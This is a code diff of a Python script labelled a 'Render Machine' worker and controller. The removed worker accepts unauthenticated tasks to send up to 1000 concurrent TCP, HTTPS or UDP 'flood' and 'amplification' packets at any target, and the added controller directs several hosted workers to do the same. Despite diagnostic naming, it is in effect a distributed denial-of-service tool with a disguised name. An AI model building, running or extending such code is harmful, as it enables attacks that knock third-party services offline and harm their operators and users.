@@ -1,430 +1,594 @@
 #!/usr/bin/env python3
 """
-Render Machine Worker
----------------------
-Run one copy on each render machine. Connects to controller and registers.
+Render Machine Controller
+-------------------------
+Direct control of render workers via their URLs.
 
 Configuration:
-  Edit the settings below, then run: python render_worker.py
+  Edit the WORKERS list below with your render machine URLs.
 
-The worker automatically registers with the controller and sends heartbeats.
+No server needed - controller directly sends commands to workers.
 """
 import json
 import os
-import socket
-import time
-import threading
-import struct
-import random
-import uuid
 import sys
-import argparse
-from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+import time
 from http.client import HTTPConnection, HTTPSConnection
-from concurrent.futures import ThreadPoolExecutor
-from urllib.parse import urlsplit
+from urllib.parse import urlparse
+from datetime import datetime
+from typing import Dict, List, Optional
 
 # ============================================================================
-# CONFIGURATION - Edit these settings
+# CONFIGURATION - Edit your render machine URLs here
 # ============================================================================
-CONTROLLER_HOST = "37.19.221.149"  # Change to your controller's IP
-CONTROLLER_PORT = 9000              # Controller port (default: 9000)
-WORKER_PORT = 8080                  # This worker's listen port
-WORKER_NAME = socket.gethostname()  # Worker name (or set custom name)
-CONCURRENCY = 100                   # Concurrent requests (1-1000)
+WORKERS = [
+    {"name": "Render-1", "url": "https://onezv.onrender.com"},
+    {"name": "Render-2", "url": "https://onezv-1.onrender.com"},
+    {"name": "Render-3", "url": "https://onezv-2.onrender.com"},
+]
 # ============================================================================
 
-MAX_PAYLOAD_BYTES = 65507  # Maximum UDP payload size
-TIMEOUT_SECONDS = 4
-HEARTBEAT_INTERVAL = 10  # Send heartbeat every 10 seconds
-
-WORKER_ID = str(uuid.uuid4())
-
-# Task statistics
-stats_lock = threading.Lock()
-stats = {
-    "total_requests": 0,
-    "successful": 0,
-    "failed": 0,
-    "active": 0,
-    "concurrency": CONCURRENCY
-}
-
-
-def register_with_controller():
-    """Register this worker with the controller"""
-    if not CONTROLLER_HOST:
-        print("[!] CONTROLLER_HOST not set - worker will not register")
-        return False
+class RenderController:
+    def __init__(self):
+        self.workers = WORKERS
+        self.selected_workers: List[int] = []
+        self.requests_per_worker = 100
+        self.udp_payload_size = 1024
+        self.udp_payload_type = "random"
+        self.udp_packet_count = 1
+        self.worker_stats = {}
     
-    try:
-        conn = HTTPConnection(CONTROLLER_HOST, CONTROLLER_PORT, timeout=10)
-        # Only send worker ID, name, and port - no IP/host info
-        # Controller will detect worker's IP from the connection
-        body = json.dumps({
-            "worker_id": WORKER_ID,
-            "name": WORKER_NAME,
-            "port": WORKER_PORT
-        }).encode("utf-8")
+    def api_call(self, worker: dict, method: str, path: str, body: Optional[dict] = None) -> dict:
+        """Make HTTP request to worker via their URL"""
+        parsed = urlparse(worker["url"])
+        use_https = parsed.scheme == "https"
+        host = parsed.netloc
         
-        headers = {
-            "Content-Type": "application/json",
-            "Content-Length": str(len(body))
-        }
-        
-        conn.request("POST", "/register", body, headers)
-        response = conn.getresponse()
-        conn.close()
-        
-        if response.status == 200:
-            print(f"[+] Registered with controller at {CONTROLLER_HOST}:{CONTROLLER_PORT}")
-            return True
+        if use_https:
+            conn = HTTPSConnection(host, timeout=10)
         else:
-            print(f"[-] Registration failed: HTTP {response.status}")
-            return False
-    except Exception as exc:
-        print(f"[-] Could not register with controller: {exc}")
-        return False
-
-
-def send_heartbeat():
-    """Send periodic heartbeat to controller"""
-    while True:
-        time.sleep(HEARTBEAT_INTERVAL)
-        
-        if not CONTROLLER_HOST:
-            continue
+            conn = HTTPConnection(host, timeout=10)
         
         try:
-            with stats_lock:
-                stats_copy = dict(stats)
+            headers = {}
             
-            conn = HTTPConnection(CONTROLLER_HOST, CONTROLLER_PORT, timeout=5)
-            body = json.dumps({
-                "worker_id": WORKER_ID,
-                "stats": stats_copy
-            }).encode("utf-8")
+            if body is not None:
+                payload = json.dumps(body).encode("utf-8")
+                headers["Content-Type"] = "application/json"
+                headers["Content-Length"] = str(len(payload))
+            else:
+                payload = None
             
-            headers = {
-                "Content-Type": "application/json",
-                "Content-Length": str(len(body))
-            }
-            
-            conn.request("POST", "/heartbeat", body, headers)
+            conn.request(method, path, payload, headers)
             response = conn.getresponse()
+            
+            if response.status >= 400:
+                error_data = response.read().decode("utf-8")
+                raise RuntimeError(f"HTTP {response.status}: {error_data}")
+            
+            return json.loads(response.read().decode("utf-8"))
+        finally:
             conn.close()
-        except Exception:
-            pass  # Silently fail on heartbeat errors
-
-
-def generate_udp_payload(size=1024, payload_type="random"):
-    """
-    Generate advanced UDP payload
     
-    Types:
-    - random: Random bytes
-    - pattern: Repeating pattern
-    - amplification: Structured data for testing
-    - flood: High-entropy data
-    """
-    if payload_type == "pattern":
-        # Repeating pattern
-        pattern = b"ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
-        return (pattern * (size // len(pattern) + 1))[:size]
+    def clear_screen(self):
+        """Clear terminal screen"""
+        os.system('cls' if os.name == 'nt' else 'clear')
     
-    elif payload_type == "amplification":
-        # Structured payload with header
-        header = struct.pack("!I", int(time.time()))  # Timestamp
-        header += struct.pack("!H", size)  # Payload size
-        header += struct.pack("!H", random.randint(1, 65535))  # Random ID
-        data = header + os.urandom(size - len(header))
-        return data[:size]
-    
-    elif payload_type == "flood":
-        # High-entropy random data
-        return os.urandom(size)
-    
-    else:  # "random" default
-        # Standard random payload
-        return os.urandom(size)
-
-
-def update_stats(success=None):
-    """Update statistics"""
-    with stats_lock:
-        if success is True:
-            stats["successful"] += 1
-        elif success is False:
-            stats["failed"] += 1
-
-
-def report(task, ok, summary):
-    """Update local statistics"""
-    update_stats(ok)
-    status = "OK" if ok else "FAIL"
-    print(f"[{status}] {task.get('kind', '?')} to {task.get('target', '?')}: {summary}")
-
-
-def tcp_test(task):
-    host = task["target"]
-    port = int(task["port"])
-    start = time.monotonic()
-    with socket.create_connection((host, port), timeout=TIMEOUT_SECONDS):
-        elapsed = (time.monotonic() - start) * 1000
-    return f"TCP connected to {host}:{port} in {elapsed:.1f} ms"
-
-
-def udp_test(task):
-    """
-    Advanced UDP test with configurable payload
-    
-    Parameters:
-    - target: IP or hostname
-    - port: UDP port
-    - size: Payload size in bytes (default: 1024, max: 65507)
-    - payload_type: Type of payload (random, pattern, amplification, flood)
-    - count: Number of packets to send (default: 1)
-    """
-    host = task["target"]
-    port = int(task["port"])
-    size = min(int(task.get("size", 1024)), MAX_PAYLOAD_BYTES)
-    payload_type = task.get("payload_type", "random")
-    packet_count = int(task.get("packet_count", 1))
-    
-    start = time.monotonic()
-    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    
-    try:
-        sock.settimeout(TIMEOUT_SECONDS)
+    def print_header(self):
+        """Print application header"""
+        online_count = sum(1 for w in self.worker_stats.values() if w.get("online", False))
+        total_count = len(self.workers)
         
-        # Send packets
-        bytes_sent = 0
-        for i in range(packet_count):
-            payload = generate_udp_payload(size, payload_type)
-            sock.sendto(payload, (host, port))
-            bytes_sent += len(payload)
+        print("\n" + "=" * 70)
+        print("             RENDER MACHINE CONTROLLER")
+        print("=" * 70)
+        print(f"  Machines: {online_count}/{total_count} online")
+        print(f"  Time: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
+        print("=" * 70)
+    
+    def print_separator(self):
+        """Print section separator"""
+        print("-" * 70)
+    
+    def check_workers(self):
+        """Check health status of all workers"""
+        print("[*] Checking worker status...")
+        self.worker_stats = {}
         
-        elapsed = (time.monotonic() - start) * 1000
-        return f"UDP sent {packet_count} packet(s) ({bytes_sent} bytes) to {host}:{port} in {elapsed:.1f} ms (type: {payload_type})"
-    
-    finally:
-        sock.close()
-
-
-def udp_echo_test(task):
-    """
-    UDP echo test - sends and waits for response
-    """
-    host = task["target"]
-    port = int(task["port"])
-    size = min(int(task.get("size", 32)), MAX_PAYLOAD_BYTES)
-    
-    probe = generate_udp_payload(size, "random")
-    
-    start = time.monotonic()
-    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    
-    try:
-        sock.settimeout(TIMEOUT_SECONDS)
-        sock.sendto(probe, (host, port))
-        data, peer = sock.recvfrom(MAX_PAYLOAD_BYTES)
-        elapsed = (time.monotonic() - start) * 1000
-        
-        if data == probe:
-            return f"UDP echo verified from {peer[0]}:{peer[1]} in {elapsed:.1f} ms; {len(probe)} bytes"
-        else:
-            return f"UDP response from {peer[0]}:{peer[1]} in {elapsed:.1f} ms; sent {len(probe)} bytes, received {len(data)} bytes (different)"
-    
-    finally:
-        sock.close()
-
-
-def https_test(task):
-    parsed = urlsplit(task["target"])
-    if parsed.scheme != "https" or not parsed.hostname:
-        raise ValueError("Only valid HTTPS URLs are accepted")
-    
-    start = time.monotonic()
-    conn = HTTPSConnection(parsed.hostname, parsed.port or 443, timeout=TIMEOUT_SECONDS)
-    try:
-        path = parsed.path or "/"
-        if parsed.query:
-            path += "?" + parsed.query
-        
-        conn.request("GET", path, headers={"User-Agent": "RenderMachineDiagnostic/1.0"})
-        response = conn.getresponse()
-        status = response.status
-        sample = response.read(1400)
-        elapsed = (time.monotonic() - start) * 1000
-        return f"HTTPS status={status}, response_sample={len(sample)} bytes, {elapsed:.1f} ms"
-    finally:
-        conn.close()
-
-
-def execute(task):
-    kind = task.get("kind")
-    if kind == "tcp":
-        return tcp_test(task)
-    if kind == "udp":
-        return udp_test(task)
-    if kind == "udp_echo":
-        return udp_echo_test(task)
-    if kind == "https":
-        return https_test(task)
-    raise ValueError("Unknown task type")
-
-
-def process_task(task):
-    """Process a single task"""
-    with stats_lock:
-        stats["active"] += 1
-        stats["total_requests"] += 1
-    
-    try:
-        summary = execute(task)
-        report(task, True, summary)
-    except Exception as exc:
-        report(task, False, str(exc))
-    finally:
-        with stats_lock:
-            stats["active"] -= 1
-
-
-class WorkerHandler(BaseHTTPRequestHandler):
-    server_version = "RenderWorker/1.0"
-    
-    def log_message(self, fmt, *args):
-        pass  # Suppress default logging
-    
-    def send_json(self, status, obj):
-        body = json.dumps(obj).encode("utf-8")
-        self.send_response(status)
-        self.send_header("Content-Type", "application/json")
-        self.send_header("Content-Length", str(len(body)))
-        self.end_headers()
-        self.wfile.write(body)
-    
-    def do_GET(self):
-        if self.path == "/health":
-            with stats_lock:
-                data = dict(stats)
-            return self.send_json(200, {
-                "status": "ok",
-                "name": WORKER_NAME,
-                "concurrency": CONCURRENCY,
-                "stats": data
-            })
-        
-        return self.send_json(404, {"error": "not found"})
-    
-    def do_POST(self):
-        if self.path == "/task":
+        for idx, worker in enumerate(self.workers):
             try:
-                length = int(self.headers.get("Content-Length", "0"))
-                if length > 65536:
-                    return self.send_json(400, {"error": "payload too large"})
-                
-                body = json.loads(self.rfile.read(length).decode("utf-8"))
-                count = body.get("count", 1)
-                
-                if count < 1 or count > 1000:
-                    return self.send_json(400, {"error": "count must be 1-1000"})
-                
-                # Submit tasks to executor
-                for _ in range(count):
-                    executor.submit(process_task, body)
-                
-                return self.send_json(200, {"queued": count})
+                data = self.api_call(worker, "GET", "/health")
+                self.worker_stats[idx] = {
+                    "online": True,
+                    "name": data.get("name", worker.get("name", "Unknown")),
+                    "concurrency": data.get("concurrency", 0),
+                    "stats": data.get("stats", {})
+                }
             except Exception as exc:
-                return self.send_json(400, {"error": str(exc)})
+                self.worker_stats[idx] = {
+                    "online": False,
+                    "error": str(exc)
+                }
+    
+    def list_workers(self, show_header: bool = True):
+        """List all configured workers"""
+        if show_header:
+            self.clear_screen()
+            self.print_header()
+            print("\n[WORKER STATUS]\n")
         
-        return self.send_json(404, {"error": "not found"})
-
-
-def parse_args():
-    """Parse command line arguments (optional - overrides config)"""
-    global CONTROLLER_HOST, CONTROLLER_PORT, WORKER_PORT, WORKER_NAME, CONCURRENCY
-    global stats
+        self.check_workers()
+        
+        if not self.workers:
+            print("  [!] No workers configured")
+            print("  [*] Edit WORKERS list at the top of render_controller.py")
+            return []
+        
+        print(f"  {'#':<3} {'NAME':<20} {'URL':<35} {'STATUS':<10} {'ACTIVE'}")
+        self.print_separator()
+        
+        for idx, worker in enumerate(self.workers):
+            selected = "[x]" if idx in self.selected_workers else "[ ]"
+            name = worker.get("name", "Unknown")
+            url = worker.get("url", "")[:33]
+            
+            stat = self.worker_stats.get(idx, {})
+            if stat.get("online"):
+                status = "[+] ONLINE"
+                stats_data = stat.get("stats", {})
+                active = stats_data.get("active", 0)
+                concurrency = stat.get("concurrency", 0)
+                active_str = f"{active}/{concurrency}" if concurrency else "N/A"
+            else:
+                status = "[-] OFFLINE"
+                active_str = "N/A"
+            
+            print(f"  {selected} {idx+1:>2}. {name:<20} {url:<35} {status:<10} {active_str}")
+        
+        return self.workers
     
-    parser = argparse.ArgumentParser(
-        description='Render Worker - Edit CONTROLLER_HOST in script or use arguments',
-        formatter_class=argparse.RawDescriptionHelpFormatter,
-        epilog='''
-Configuration:
-  Edit CONTROLLER_HOST at the top of render_worker.py
-  
-Or use command-line arguments to override:
-  python render_worker.py --controller-host 192.168.1.100
-  python render_worker.py --controller-host 192.168.1.100 --concurrency 200
-        '''
-    )
+    def select_workers(self):
+        """Interactive worker selection"""
+        worker_list = self.list_workers()
+        if not worker_list:
+            input("\nPress Enter to continue...")
+            return
+        
+        print(f"\n  Currently selected: {len(self.selected_workers)} worker(s)")
+        self.print_separator()
+        print("\n  Options:")
+        print("    all       - Select all workers")
+        print("    online    - Select only online workers")
+        print("    none      - Clear selection")
+        print("    1,2,3     - Select specific workers by number")
+        print("    1-5       - Select range of workers")
+        print("    cancel    - Return to main menu")
+        
+        choice = input("\n  Select workers > ").strip().lower()
+        
+        if choice == "cancel":
+            return
+        elif choice == "all":
+            self.selected_workers = list(range(len(worker_list)))
+            print(f"  [+] Selected all {len(self.selected_workers)} workers")
+        elif choice == "online":
+            self.selected_workers = [i for i, s in self.worker_stats.items() if s.get("online")]
+            print(f"  [+] Selected {len(self.selected_workers)} online workers")
+        elif choice == "none":
+            self.selected_workers = []
+            print("  [+] Selection cleared")
+        else:
+            try:
+                indices = []
+                for part in choice.split(","):
+                    if "-" in part:
+                        start, end = map(int, part.split("-"))
+                        indices.extend(range(start, end + 1))
+                    else:
+                        indices.append(int(part))
+                
+                self.selected_workers = []
+                for idx in indices:
+                    if 1 <= idx <= len(worker_list):
+                        self.selected_workers.append(idx - 1)
+                
+                print(f"  [+] Selected {len(self.selected_workers)} worker(s)")
+            except Exception as exc:
+                print(f"  [ERROR] Invalid selection: {exc}")
+        
+        input("\nPress Enter to continue...")
     
-    parser.add_argument('--controller-host', help='Controller IP/hostname (overrides config)')
-    parser.add_argument('--port', type=int, help='Worker listen port (overrides config)')
-    parser.add_argument('--controller-port', type=int, help='Controller port (overrides config)')
-    parser.add_argument('--name', help='Worker name (overrides config)')
-    parser.add_argument('--concurrency', type=int, help='Concurrent requests (overrides config)')
+    def configure_request_rate(self):
+        """Configure number of concurrent requests per worker"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[CONCURRENCY CONFIGURATION]\n")
+        self.print_separator()
+        print(f"\n  Current: {self.requests_per_worker} concurrent requests per worker")
+        print(f"  Selected workers: {len(self.selected_workers)}")
+        print(f"  Total concurrent: {self.requests_per_worker * len(self.selected_workers)}")
+        self.print_separator()
+        
+        try:
+            rate = input("\n  Enter concurrent requests per worker (1-1000): ").strip()
+            if not rate:
+                return
+            
+            rate = int(rate)
+            if 1 <= rate <= 1000:
+                self.requests_per_worker = rate
+                print(f"  [+] Concurrency set to {rate} per worker")
+            else:
+                print("  [ERROR] Must be between 1 and 1000")
+        except ValueError:
+            print("  [ERROR] Invalid number")
+        except KeyboardInterrupt:
+            pass
+        
+        input("\nPress Enter to continue...")
     
-    args = parser.parse_args()
+    def configure_udp_payload(self):
+        """Configure UDP payload settings"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[UDP PAYLOAD CONFIGURATION]\n")
+        self.print_separator()
+        print(f"\n  Current Settings:")
+        print(f"    Payload Size: {self.udp_payload_size} bytes (max: 65507)")
+        print(f"    Payload Type: {self.udp_payload_type}")
+        print(f"    Packets per Request: {self.udp_packet_count}")
+        
+        print(f"\n  Available Payload Types:")
+        print(f"    random         - Standard random bytes")
+        print(f"    pattern        - Repeating ASCII pattern")
+        print(f"    amplification  - Structured with headers")
+        print(f"    flood          - High-entropy random data")
+        
+        self.print_separator()
+        
+        try:
+            print("\n  [Enter to keep current value]")
+            
+            size = input(f"  Payload size (1-65507) [{self.udp_payload_size}]: ").strip()
+            if size:
+                size = int(size)
+                if 1 <= size <= 65507:
+                    self.udp_payload_size = size
+                else:
+                    print("  [ERROR] Size must be 1-65507")
+            
+            ptype = input(f"  Payload type (random/pattern/amplification/flood) [{self.udp_payload_type}]: ").strip().lower()
+            if ptype and ptype in ["random", "pattern", "amplification", "flood"]:
+                self.udp_payload_type = ptype
+            elif ptype:
+                print("  [ERROR] Invalid payload type")
+            
+            packets = input(f"  Packets per request (1-1000) [{self.udp_packet_count}]: ").strip()
+            if packets:
+                packets = int(packets)
+                if 1 <= packets <= 1000:
+                    self.udp_packet_count = packets
+                else:
+                    print("  [ERROR] Packets must be 1-1000")
+            
+            print(f"\n  [+] UDP configuration updated")
+        except ValueError:
+            print("  [ERROR] Invalid input")
+        except KeyboardInterrupt:
+            pass
+        
+        input("\nPress Enter to continue...")
     
-    # Override config with command-line arguments if provided
-    if args.controller_host:
-        CONTROLLER_HOST = args.controller_host
-    if args.port:
-        WORKER_PORT = args.port
-    if args.controller_port:
-        CONTROLLER_PORT = args.controller_port
-    if args.name:
-        WORKER_NAME = args.name
-    if args.concurrency:
-        CONCURRENCY = args.concurrency
+    def send_requests(self, kind: str, target: str, port: Optional[int] = None):
+        """Send requests to selected workers"""
+        if not self.selected_workers:
+            print("  [!] No workers selected!")
+            return
+        
+        task = {"kind": kind, "target": target, "count": self.requests_per_worker}
+        if port is not None:
+            task["port"] = port
+        
+        # Add UDP-specific parameters
+        if kind == "udp":
+            task["size"] = self.udp_payload_size
+            task["payload_type"] = self.udp_payload_type
+            task["packet_count"] = self.udp_packet_count
+        
+        print(f"\n  [*] Sending {self.requests_per_worker} concurrent requests to each worker...\n")
+        
+        total_sent = 0
+        failed = 0
+        
+        for idx in self.selected_workers:
+            worker = self.workers[idx]
+            try:
+                result = self.api_call(worker, "POST", "/task", task)
+                queued = result.get("queued", 0)
+                total_sent += queued
+                print(f"    [+] {worker.get('name', 'Unknown')}: Queued {queued} requests")
+            except Exception as exc:
+                failed += 1
+                print(f"    [-] {worker.get('name', 'Unknown')}: Failed - {exc}")
+        
+        print(f"\n  [*] Total queued: {total_sent} requests")
+        if failed > 0:
+            print(f"  [!] Failed workers: {failed}")
     
-    # Validate
-    if not CONTROLLER_HOST:
-        print("\n[ERROR] CONTROLLER_HOST not set!")
-        print("Edit the CONTROLLER_HOST setting at the top of render_worker.py")
-        print("Or use: python render_worker.py --controller-host 192.168.1.100")
-        sys.exit(1)
+    def send_tcp_test(self):
+        """Send TCP connection test"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[TCP CONNECTION TEST]\n")
+        self.print_separator()
+        
+        if not self.selected_workers:
+            print("  [!] No workers selected! Select workers first.")
+            input("\nPress Enter to continue...")
+            return
+        
+        try:
+            target = input("  Target IP/hostname: ").strip()
+            if not target:
+                return
+            
+            port = int(input("  Target port: ").strip())
+            if not 1 <= port <= 65535:
+                print("  [ERROR] Port must be 1-65535")
+                input("\nPress Enter to continue...")
+                return
+            
+            print(f"\n  Target: {target}:{port}")
+            print(f"  Workers: {len(self.selected_workers)}")
+            print(f"  Concurrent per worker: {self.requests_per_worker}")
+            print(f"  Total concurrent: {self.requests_per_worker * len(self.selected_workers)}")
+            
+            confirm = input("\n  Send requests? [y/N]: ").strip().lower()
+            if confirm != "y":
+                return
+            
+            self.send_requests("tcp", target, port)
+        except ValueError:
+            print("  [ERROR] Invalid port number")
+        except KeyboardInterrupt:
+            print("\n  [!] Cancelled")
+        
+        input("\nPress Enter to continue...")
     
-    if CONCURRENCY < 1 or CONCURRENCY > 1000:
-        print("[ERROR] Concurrency must be between 1 and 1000")
-        sys.exit(1)
+    def send_udp_test(self):
+        """Send UDP test with advanced payload"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[UDP TEST]\n")
+        self.print_separator()
+        
+        if not self.selected_workers:
+            print("  [!] No workers selected! Select workers first.")
+            input("\nPress Enter to continue...")
+            return
+        
+        try:
+            target = input("  Target IP/hostname: ").strip()
+            if not target:
+                return
+            
+            port = int(input("  Target port: ").strip())
+            if not 1 <= port <= 65535:
+                print("  [ERROR] Port must be 1-65535")
+                input("\nPress Enter to continue...")
+                return
+            
+            print(f"\n  Target: {target}:{port}")
+            print(f"  Workers: {len(self.selected_workers)}")
+            print(f"  Concurrent per worker: {self.requests_per_worker}")
+            print(f"  Payload: {self.udp_payload_size} bytes ({self.udp_payload_type})")
+            print(f"  Packets per request: {self.udp_packet_count}")
+            print(f"  Total concurrent: {self.requests_per_worker * len(self.selected_workers)}")
+            print(f"  Total packets: {self.requests_per_worker * len(self.selected_workers) * self.udp_packet_count}")
+            
+            confirm = input("\n  Send requests? [y/N]: ").strip().lower()
+            if confirm != "y":
+                return
+            
+            self.send_requests("udp", target, port)
+        except ValueError:
+            print("  [ERROR] Invalid port number")
+        except KeyboardInterrupt:
+            print("\n  [!] Cancelled")
+        
+        input("\nPress Enter to continue...")
     
-    # Update stats with concurrency
-    stats["concurrency"] = CONCURRENCY
+    def send_udp_echo_test(self):
+        """Send UDP echo test"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[UDP ECHO TEST]\n")
+        self.print_separator()
+        
+        if not self.selected_workers:
+            print("  [!] No workers selected! Select workers first.")
+            input("\nPress Enter to continue...")
+            return
+        
+        try:
+            target = input("  Target IP/hostname: ").strip()
+            if not target:
+                return
+            
+            port = int(input("  Target port: ").strip())
+            if not 1 <= port <= 65535:
+                print("  [ERROR] Port must be 1-65535")
+                input("\nPress Enter to continue...")
+                return
+            
+            print(f"\n  Target: {target}:{port}")
+            print(f"  Workers: {len(self.selected_workers)}")
+            print(f"  Concurrent per worker: {self.requests_per_worker}")
+            print(f"  Total concurrent: {self.requests_per_worker * len(self.selected_workers)}")
+            
+            confirm = input("\n  Send requests? [y/N]: ").strip().lower()
+            if confirm != "y":
+                return
+            
+            self.send_requests("udp_echo", target, port)
+        except ValueError:
+            print("  [ERROR] Invalid port number")
+        except KeyboardInterrupt:
+            print("\n  [!] Cancelled")
+        
+        input("\nPress Enter to continue...")
+    
+    def send_https_test(self):
+        """Send HTTPS GET test"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[HTTPS GET TEST]\n")
+        self.print_separator()
+        
+        if not self.selected_workers:
+            print("  [!] No workers selected! Select workers first.")
+            input("\nPress Enter to continue...")
+            return
+        
+        try:
+            url = input("  HTTPS URL: ").strip()
+            if not url.startswith("https://"):
+                print("  [ERROR] URL must start with https://")
+                input("\nPress Enter to continue...")
+                return
+            
+            print(f"\n  Target: {url}")
+            print(f"  Workers: {len(self.selected_workers)}")
+            print(f"  Concurrent per worker: {self.requests_per_worker}")
+            print(f"  Total concurrent: {self.requests_per_worker * len(self.selected_workers)}")
+            
+            confirm = input("\n  Send requests? [y/N]: ").strip().lower()
+            if confirm != "y":
+                return
+            
+            self.send_requests("https", url)
+        except KeyboardInterrupt:
+            print("\n  [!] Cancelled")
+        
+        input("\nPress Enter to continue...")
+    
+    def show_summary(self):
+        """Show configuration summary"""
+        self.clear_screen()
+        self.print_header()
+        print("\n[CONFIGURATION SUMMARY]\n")
+        self.print_separator()
+        
+        self.check_workers()
+        
+        print(f"\n  Selected Workers: {len(self.selected_workers)}/{len(self.workers)}")
+        for idx in self.selected_workers:
+            worker = self.workers[idx]
+            stat = self.worker_stats.get(idx, {})
+            status = "[+]" if stat.get("online") else "[-]"
+            name = worker.get("name", "Unknown")
+            
+            if stat.get("online"):
+                stats_data = stat.get("stats", {})
+                info = f"Active: {stats_data.get('active', 0)}, Total: {stats_data.get('total_requests', 0)}, OK: {stats_data.get('successful', 0)}, Fail: {stats_data.get('failed', 0)}"
+                print(f"    {status} {name} - {info}")
+            else:
+                print(f"    {status} {name} - OFFLINE")
+        
+        if not self.selected_workers:
+            print("    (none)")
+        
+        print(f"\n  Concurrent per Worker: {self.requests_per_worker}")
+        print(f"  Total Concurrent: {self.requests_per_worker * len(self.selected_workers)}")
+        print(f"\n  UDP Settings:")
+        print(f"    Payload: {self.udp_payload_size} bytes ({self.udp_payload_type})")
+        print(f"    Packets: {self.udp_packet_count} per request")
+        
+        self.print_separator()
+        input("\nPress Enter to continue...")
+    
+    def main_menu(self):
+        """Display main menu and handle user input"""
+        while True:
+            self.clear_screen()
+            self.print_header()
+            
+            print(f"\n  Selected: {len(self.selected_workers)} worker(s)")
+            print(f"  Concurrency: {self.requests_per_worker} per worker")
+            print(f"  UDP: {self.udp_payload_size}B {self.udp_payload_type}, {self.udp_packet_count} pkt/req")
+            self.print_separator()
+            
+            print("\n  WORKER MANAGEMENT:")
+            print("    1. List workers")
+            print("    2. Select workers")
+            print("    3. Configure concurrency")
+            
+            print("\n  ACTIONS:")
+            print("    4. Send TCP connection test")
+            print("    5. Send UDP test (advanced payload)")
+            print("    6. Send UDP echo test")
+            print("    7. Send HTTPS GET test")
+            
+            print("\n  CONFIGURATION:")
+            print("    8. Configure UDP payload")
+            print("    9. Show summary")
+            
+            print("\n  OTHER:")
+            print("    0. Exit")
+            
+            self.print_separator()
+            
+            try:
+                choice = input("\n  Select option > ").strip().lower()
+                
+                if choice == "0":
+                    print("\n  [*] Goodbye!\n")
+                    sys.exit(0)
+                elif choice == "1":
+                    self.list_workers()
+                    input("\nPress Enter to continue...")
+                elif choice == "2":
+                    self.select_workers()
+                elif choice == "3":
+                    self.configure_request_rate()
+                elif choice == "4":
+                    self.send_tcp_test()
+                elif choice == "5":
+                    self.send_udp_test()
+                elif choice == "6":
+                    self.send_udp_echo_test()
+                elif choice == "7":
+                    self.send_https_test()
+                elif choice == "8":
+                    self.configure_udp_payload()
+                elif choice == "9":
+                    self.show_summary()
+                else:
+                    print("\n  [ERROR] Invalid option")
+                    time.sleep(1)
+            except KeyboardInterrupt:
+                print("\n\n  [*] Goodbye!\n")
+                sys.exit(0)
+            except Exception as exc:
+                print(f"\n  [ERROR] {exc}")
+                input("\nPress Enter to continue...")
 
 
 def main():
-    global executor
+    """Entry point"""
+    print("\n[*] Render Machine Controller")
+    print("=" * 70)
+    print(f"[*] Configured workers: {len(WORKERS)}")
+    print("=" * 70)
     
-    # Parse arguments (allows overriding config)
-    parse_args()
+    if not WORKERS:
+        print("\n[ERROR] No workers configured!")
+        print("Edit the WORKERS list at the top of render_controller.py")
+        sys.exit(1)
     
-    print(f"\n[*] Worker '{WORKER_NAME}' (ID: {WORKER_ID[:8]}...)")
-    print(f"[*] Listening on port {WORKER_PORT}")
-    print(f"[*] Concurrency: {CONCURRENCY}")
-    print(f"[*] Controller: {CONTROLLER_HOST}:{CONTROLLER_PORT}")
-    print(f"[*] No authentication required")
-    
-    # Register with controller
-    if register_with_controller():
-        # Start heartbeat thread
-        heartbeat_thread = threading.Thread(target=send_heartbeat, daemon=True)
-        heartbeat_thread.start()
-    else:
-        print("[!] Failed to register, but will continue listening for tasks")
-    
-    executor = ThreadPoolExecutor(max_workers=CONCURRENCY)
-    
-    server = ThreadingHTTPServer(("0.0.0.0", WORKER_PORT), WorkerHandler)
-    
-    try:
-        print(f"[*] Ready to receive tasks")
-        server.serve_forever()
-    except KeyboardInterrupt:
-        print("\n[*] Shutting down...")
-        executor.shutdown(wait=True)
-        server.shutdown()
+    # Start UI
+    controller = RenderController()
+    controller.main_menu()
 
 
 if __name__ == "__main__":
